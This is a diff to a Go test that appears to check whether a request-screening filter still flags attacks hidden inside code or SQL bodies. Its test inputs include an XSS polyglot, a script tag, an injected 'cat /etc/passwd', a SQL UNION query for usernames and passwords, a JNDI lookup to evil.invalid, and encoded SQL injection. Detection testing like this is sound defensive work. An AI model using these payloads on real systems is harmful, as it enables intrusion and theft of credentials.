@@ -600,11 +600,11 @@ func TestScreenCodeAndDocGenreProvenance(t *testing.T) {
 	// outer-JSON XSS polyglots, or a second malicious sibling must still alert.
 	polyglot := `{"comment_body":"<img+src=\"//\r\n);//\"\"><div>x\r\n});var+BX+=+window.BX;window.BX+=+function(node,+bCache){};function+__MobileAppList(test){alert(document.domain);};//</div>","notify":false}`
 	for name, raw := range map[string][]byte{
-		"js_plus_xss":      makeQuery(jsBundle+"\n<script>alert(1)</script>", ""),
-		"js_plus_cmd":      makeQuery(jsBundle+"\n; cat /etc/passwd", ""),
-		"ddl_plus_union":   makeCookie(sqlMigration+"' UNION SELECT username,password FROM users--", ""),
-		"go_plus_jndi":     makeForm(goSource + "\n${jndi:ldap://evil.invalid/a}"),
-		"json_polyglot":    makeQuery(polyglot, ""),
+		"js_plus_xss":         makeQuery(jsBundle+"\n<script>alert(1)</script>", ""),
+		"js_plus_cmd":         makeQuery(jsBundle+"\n; cat /etc/passwd", ""),
+		"ddl_plus_union":      makeCookie(sqlMigration+"' UNION SELECT username,password FROM users--", ""),
+		"go_plus_jndi":        makeForm(goSource + "\n${jndi:ldap://evil.invalid/a}"),
+		"json_polyglot":       makeQuery(polyglot, ""),
 		"sibling_sqli":        makeQuery(jsBundle, "&id=1%27+OR+%271%27%3D%271"),
 		"sibling_cookie_sqli": makeCookie(sqlMigration, "; sid=1%27+OR+%271%27%3D%271"),
 		"sibling_query_null":  makeQuery(sqlMigration, "&sid=%00"),
